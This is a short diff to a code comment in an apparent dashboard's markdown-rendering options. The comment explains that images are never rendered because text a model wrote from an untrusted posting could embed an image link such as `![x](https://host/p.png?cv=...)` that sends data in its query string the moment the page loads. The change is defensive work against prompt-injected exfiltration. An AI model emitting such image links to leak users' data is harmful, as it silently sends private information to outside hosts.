@@ -1,8 +1,8 @@
 // Options every <ReactMarkdown> in the dashboard spreads in, so a markdown image
 // is never turned into an <img>.
 //
-// A report, a job description and an assistant reply are all text a model wrote
-// from an untrusted posting. `![x](https://host/p.png?cv=...)` in that text
+// A report and what stands in it are text a model wrote from an untrusted
+// posting. `![x](https://host/p.png?cv=...)` in that text
 // makes the browser request the URL as soon as the page renders, with whatever
 // the model put in the query string, and nobody has to click anything. The
 // dashboard has no reason to show a remote image inside prose, so the element is
